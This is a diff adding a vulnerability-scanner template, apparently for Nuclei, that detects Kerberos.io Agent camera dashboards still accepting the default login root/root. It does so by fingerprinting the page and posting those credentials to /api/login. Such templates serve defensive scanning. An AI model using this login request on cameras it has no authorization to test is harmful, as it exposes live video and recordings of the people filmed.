@@ -1,0 +1,56 @@
+id: kerberos-agent-default-login
+name: Kerberos.io Agent - Default Login
+author: s4e-io
+severity: high
+description: Kerberos.io Agent accepts the username root with the password root when the AGENT_USERNAME and AGENT_PASSWORD environment variables are not set. An attacker who logs in can watch the live camera stream, download recordings.
+tags:
+- kerberos-agent
+- kerberos-io
+- iot
+- camera
+- default-login
+- vuln
+- nuclei
+references:
+- https://github.com/kerberos-io/agent/blob/v3.14.3/README.md#access-the-kerberos-agent
+- https://github.com/kerberos-io/agent/blob/v3.14.3/machinery/src/routers/http/jwt_middleware.go
+info:
+  cwe-id: CWE-522
+  cvss-score: 8.3
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:L
+  imported-from: nuclei
+  limitations: Every step is sent even when an earlier one did not match; it is reported only when all of them did.
+variables:
+  username: root
+  password: root
+requests:
+- raw:
+  - 'GET / HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+- raw:
+  - 'POST /api/login HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/json
+
+
+    {"username":"root","password":"root"}'
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - status_code == 200
+    - contains(content_type, "json")
+    - contains_all(body, "\"code\":200", "\"role\":\"admin\"", "\"username\":\"root\"", "\"expire\":")
+  - type: dsl
+    condition: and
+    dsl:
+    - ((status_code_1 == 200) && contains(body_1, "<title>Kerberos Agent"))
